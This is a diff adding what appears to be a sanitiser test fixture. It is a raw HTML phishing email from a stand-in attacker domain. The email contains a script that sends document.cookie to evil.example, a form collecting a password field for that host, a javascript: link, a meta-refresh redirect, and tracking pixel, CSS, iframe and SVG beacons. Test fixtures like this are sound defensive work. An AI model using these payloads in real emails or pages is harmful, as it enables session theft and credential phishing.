@@ -1,0 +1,21 @@
+From: attacker@evil.example
+To: victim@example.com
+Subject: You won!
+Date: Thu, 04 Jan 2024 00:00:00 +0000
+Message-ID: <xss-4@evil.example>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><head>
+<meta http-equiv="refresh" content="0;url=https://evil.example/go">
+<style>body{background:url('https://evil.example/leak')}</style>
+</head><body>
+<p onclick="steal()">Click to claim your prize</p>
+<script>document.location='https://evil.example/'+document.cookie</script>
+<iframe src="https://evil.example/frame"></iframe>
+<a href="javascript:alert(document.domain)">claim</a>
+<a href="https://safe.example/ok">legit link</a>
+<img src="https://evil.example/pixel.gif" width="1" height="1">
+<svg><use href="https://evil.example/x#y"/></svg>
+<form action="https://evil.example/post"><input name="pw"></form>
+</body></html>
